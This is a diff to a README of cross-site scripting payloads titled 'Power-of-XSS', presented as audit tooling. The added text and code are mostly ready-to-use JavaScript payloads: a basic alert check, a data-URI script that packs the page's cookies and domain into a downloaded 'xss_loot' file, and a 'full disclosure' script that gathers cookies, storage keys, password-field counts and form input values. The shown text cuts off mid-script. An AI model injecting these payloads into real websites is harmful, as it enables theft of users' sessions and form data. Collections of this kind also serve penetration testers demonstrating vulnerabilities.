@@ -2,6 +2,8 @@
 
 # Power-of-XSS
 
+These payloads serve as Cross Site Scripting (XSS) tools for verifying injection vulnerabilities and extracting session related data during security audits. They automate tasks like cookie exfiltration, DOM manipulation, and data logging to demonstrate the impact of unauthorized script execution.
+
 # 1. Simple Verification
 ```bash
 <script>alert('XSS')</script>
@@ -44,7 +46,11 @@ console.log('Storage:', {
 alert('📊 FULL DUMP IN CONSOLE (F12)');
 </script>
 ```
-# 7. Full Disclosure Alert (Comprehensive)
+# 5. DATA:URI DOWNLOAD (Saves cookies as file!)
+```bash
+<script>let data='data:text/plain,PENTEST%20LOOT%0ADomain%3A'+location.host+'%0ACookies%3A'+document.cookie+'%0AForms%3A'+document.forms.length;let a=document.createElement('a');a.href=data;a.download='xss_loot.txt';a.click();alert('💾 COOKIES DOWNLOADED AS FILE!')</script>
+```
+# 6. Full Disclosure Alert (Comprehensive)
 ```bash
 <script>
 alert("🔥 PENTEST FULL DISCLOSURE 🔥\n\nDOMAIN: " + location.host + "\nPATH: " + location.pathname + "\nCOOKIES:\n" + document.cookie + "\n\nFORMS: " + document.forms.length + "\nPASSWORDS: " + document.querySelectorAll('input[type=password]').length + "\nHIDDEN: " + document.querySelectorAll('input[type=hidden]').length + "\n\nSTORAGE:\n" + Object.keys(localStorage).join('\n') + "\n" + Object.keys(sessionStorage).join('\n') + "\n\nFORM DATA:\n" + Array.from(document.querySelectorAll('input[name],textarea[name]')).slice(0, 20).map(function(i) {
